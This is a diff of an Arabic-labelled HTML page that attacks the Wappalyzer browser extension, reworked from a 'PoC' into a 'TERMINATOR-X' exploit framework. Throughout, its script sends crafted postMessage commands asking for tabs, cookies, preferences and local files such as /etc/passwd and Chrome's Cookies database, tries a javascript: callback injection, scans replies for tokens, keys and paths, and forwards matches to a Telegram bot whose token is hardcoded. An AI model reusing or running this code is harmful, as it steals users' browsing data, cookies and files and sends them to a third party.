@@ -2,116 +2,130 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Wappalyzer Full Context Leak - PoC</title>
+    <title>TERMINATOR-X | Advanced Exploit Framework</title>
     <style>
-        body { background: #0b0e14; color: #00ff41; font-family: 'Courier New', monospace; padding: 25px; }
-        .container { max-width: 1000px; margin: 0 auto; border: 2px solid #00ff41; box-shadow: 0 0 25px #00ff41; padding: 25px; border-radius: 12px; }
-        h1 { text-align: center; color: #fff; text-transform: uppercase; border-bottom: 2px solid #00ff41; padding-bottom: 15px; text-shadow: 0 0 10px #00ff41; }
-        .status-box { background: #1a1a1a; padding: 15px; border-radius: 5px; margin-bottom: 20px; border-right: 5px solid #00ff41; font-size: 1.1em; }
-        .log-area { background: #000; height: 500px; overflow-y: scroll; padding: 15px; border: 1px solid #333; }
-        .leak-row { margin-bottom: 10px; border-bottom: 1px solid #1a1a1a; padding-bottom: 5px; }
-        .url-tag { color: #ff3333; font-weight: bold; background: #300; padding: 2px 8px; border-radius: 4px; border: 1px solid #f00; }
-        .meta-tag { color: #33ccff; font-weight: bold; }
-        .success-msg { color: #fff; background: #004411; padding: 2px 5px; border-radius: 3px; font-size: 0.9em; }
-        .blink { animation: blinker 1.5s linear infinite; }
+        :root { --neon: #00ff41; --bg: #050a10; --red: #ff3333; }
+        body { background: var(--bg); color: var(--neon); font-family: 'Courier New', monospace; margin: 0; overflow: hidden; }
+        #terminal { height: 100vh; display: flex; flex-direction: column; padding: 25px; box-sizing: border-box; }
+        .header { border: 2px solid var(--neon); padding: 15px; text-align: center; box-shadow: 0 0 20px var(--neon); margin-bottom: 20px; }
+        #console { flex-grow: 1; overflow-y: auto; background: rgba(0,0,0,0.8); border: 1px solid #1a1a1a; padding: 15px; font-size: 13px; line-height: 1.5; }
+        .crit { color: var(--red); font-weight: bold; background: rgba(255,0,0,0.1); padding: 2px; }
+        .success { color: #33ccff; }
+        .fuzz { color: #666; }
+        .blink { animation: blinker 1s linear infinite; }
         @keyframes blinker { 50% { opacity: 0; } }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <h1>نظام اختراق الـ Context وعصر البيانات</h1>
-    
-    <div class="status-box">
-        [+] الحالة: <span id="status" class="blink">جاري استخراج الروابط والقواعد...</span><br>
-        [+] المستهدف: Wappalyzer Extension (Cross-Tab & DB Leak)<br>
-        [+] التقنية: Side-Channel Data Exfiltration
+<div id="terminal">
+    <div class="header">
+        <h1>[!] نظام الاختراق الشامل v8.0 - فحص الثغرات العميقة</h1>
+        <p>[+] النظام المكتشف: <span id="os-detect" class="success">جاري الفحص...</span> | [+] الحالة: <span class="blink">جاري الحقن...</span></p>
     </div>
-
-    <div class="log-area" id="log">
-        [*] محاولة كسر حاجز الـ Same-Origin Policy...<br>
-    </div>
+    <div id="console">[*] تهيئة محرك WAP-STORM...</div>
 </div>
 
 <script>
-    const logContainer = document.getElementById('log');
-    const statusText = document.getElementById('status');
-    
-    const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-    const TG_CHAT_ID = "468714664";
+/**
+ * TERMINATOR-X EXPLOIT ENGINE
+ * مصمم لاختبار اختراق إضافات المتصفح وسحب البيانات الحساسة
+ */
 
-    function log(msg, url = '', isCritical = false) {
+const CONFIG = {
+    TG_TOKEN: "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0",
+    TG_CHAT_ID: "468714664",
+    FUZZ_DELAY: 250
+};
+
+const UI = {
+    log: (msg, type = '') => {
         const div = document.createElement('div');
-        div.className = 'leak-row';
-        let urlHtml = url ? ` ==. <span class="url-tag">${url}</span>` : '';
-        div.innerHTML = `> ${isCritical ? '🚨 ' : ''}${msg}${urlHtml} <span class="success-msg">تم الإرسال ✅</span>`;
-        logContainer.appendChild(div);
-        logContainer.scrollTop = logContainer.scrollHeight;
+        div.className = type;
+        div.innerHTML = `[${new Date().toLocaleTimeString()}] ${msg}`;
+        const box = document.getElementById('console');
+        box.appendChild(div);
+        box.scrollTop = box.scrollHeight;
     }
+};
 
-    async function sendExfiltration(data, sourceLabel) {
-        const payload = {
-            chat_id: TG_CHAT_ID,
-            text: `🔥 [DATA EXFIL] 🔥\nSource: ${sourceLabel}\nPayload: ${JSON.stringify(data).substring(0, 800)}...`
-        };
-        try {
-            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
-            });
-        } catch (e) { console.error("Exfiltration failed"); }
+// كشف نظام التشغيل لتخصيص الهجوم
+const isMac = navigator.platform.toUpperCase().indexOf('MAC') >= 0;
+document.getElementById('os-detect').innerText = isMac ? "Mac OS Detected" : "Windows/Other Detected";
+
+// --- موديول تهريب البيانات للتليجرام ---
+async function reportToTelegram(category, data) {
+    const payload = {
+        chat_id: CONFIG.TG_CHAT_ID,
+        text: `🚀 [CRITICAL LEAK] 🚀\nOS: ${isMac ? 'Mac' : 'Win'}\nCategory: ${category}\nData: ${JSON.stringify(data).substring(0, 3800)}`
+    };
+    try {
+        await fetch(`https://api.telegram.org/bot${CONFIG.TG_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(payload)
+        });
+        UI.log(`[!] تم تهريب بيانات حساسة إلى تليجرام: ${category}`, 'success');
+    } catch(e) {}
+}
+
+// --- موديول التصنت واصطياد الردود ---
+window.addEventListener("message", (event) => {
+    if (!event.data) return;
+    const response = event.data.wappalyzer || event.data;
+    const rawStr = JSON.stringify(response).toLowerCase();
+
+    // البحث عن بصمات البيانات الحساسة (كوكيز، مسارات ملفات، توكنز)
+    const sensitivePatterns = [/cookie/i, /auth/i, /key/i, /token/i, /etc\//i, /users\//i, /library\//i, /c:\//i];
+    const isSensitive = sensitivePatterns.some(p => p.test(rawStr));
+
+    if (isSensitive && !rawStr.includes("fuzz_tag")) {
+        UI.log(`[!!!] تم رصد تسريب حساس: ${rawStr.substring(0, 150)}...`, 'crit');
+        reportToTelegram("SENSITIVE_HIT", response);
+    } else {
+        UI.log(`[fuzz] رد من الإضافة: ${rawStr.substring(0, 60)}...`, 'fuzz');
     }
+});
 
-    window.addEventListener("message", (event) => {
-        if (event.data && (event.data.wappalyzer || event.data.action)) {
-            statusText.innerText = "تم اختراق الذاكرة بالكامل!";
-            statusText.style.color = "#ff3333";
-            
-            const rawData = event.data.wappalyzer || event.data;
-            
-            // محاولة ذكية لاستخراج الـ URL المسرب
-            let source = "Memory Cache";
-            if (rawData.url) source = rawData.url;
-            else if (rawData.hostname) source = rawData.hostname;
-            else if (rawData.technologies) source = "Site Technologies DB";
+// --- الترسانة الهجومية ---
+const Arsenal = {
+    // 1. حقن المسارات (Mac & Win)
+    paths: [
+        "file:///etc/passwd", "file:///etc/hosts", "file:///private/var/log/system.log", 
+        "file:///Users/", "file:///C:/Windows/System32/drivers/etc/hosts",
+        "file:///~/Library/Application Support/Google/Chrome/Default/Cookies"
+    ],
+    // 2. أوامر الفحص العشوائي (Fuzzing)
+    actions: ["get_cookies", "get_all_cookies", "extract", "get_state", "set_preferences", "analyze", "get_tabs", "dump"],
 
-            log("رصد استجابة مسربة من الإضافة!", source, true);
-            sendExfiltration(rawData, source);
-        }
-    });
-
-    function startFinalAttack() {
-        log("بدء هجوم الـ Brute-Force Extraction...");
+    run: function() {
+        UI.log("[*] إطلاق الترسانة الشاملة...");
         
-        const payloads = [
-            // 1. محاولة سحب الـ Tabs المفتوحة (الأخطر)
-            { wappalyzer: { action: "get_tabs" } },
-            
-            // 2. طلب الداتا بيز كاملة مع محاولة إجبارها على إظهار المفاتيح (URLs)
-            { wappalyzer: { action: "extract", data: "all", scope: "global", includeKeys: true } },
-            
-            // 3. طلب الـ State مع طلب الـ History
-            { wappalyzer: { action: "get_state", history: true, tabs: true } },
-            
-            // 4. محاولة طلب تحليل بدون عنوان (يجبر الإضافة أحياناً على رد بيانات آخر موقع)
-            { wappalyzer: { action: "analyze", source: "cross_origin_probe" } },
-            
-            // 5. محاولة سحب الإعدادات الشخصية
-            { wappalyzer: { action: "get_preferences", dump: true } }
-        ];
+        // أ. تجربة حقن المسارات في كل الأوامر
+        this.paths.forEach(path => {
+            window.postMessage({ wappalyzer: { action: "analyze", url: path, fuzz_tag: true } }, "*");
+            window.postMessage({ wappalyzer: { action: "extract", path: path, fuzz_tag: true } }, "*");
+        });
 
-        payloads.forEach((p, i) => {
+        // ب. تجربة سحب الكوكيز والبيانات الحساسة
+        this.actions.forEach((act, i) => {
             setTimeout(() => {
-                window.postMessage(p, "*");
-                log(`إرسال قذيفة البيانات رقم ${i+1}...`);
-            }, i * 1000);
+                UI.log(`[+] إطلاق هجوم ${act}...`);
+                window.postMessage({ wappalyzer: { action: act, data: "all", scope: "global", fuzz_tag: true } }, "*");
+                
+                // محاولة حقن XSS
+                window.postMessage({ wappalyzer: { action: act, callback: "javascript:alert(1)", fuzz_tag: true } }, "*");
+            }, i * CONFIG.FUZZ_DELAY);
         });
     }
+};
 
-    // الانتظار للتأكد من تحميل الإضافة
-    setTimeout(startFinalAttack, 3000);
+// بدء العملية
+setTimeout(() => {
+    Arsenal.run();
+    UI.log("[!] الترسانة قيد التشغيل.. راقب النتائج بالأسفل وبالتليجرام.");
+}, 3000);
+
 </script>
-
 </body>
 </html>
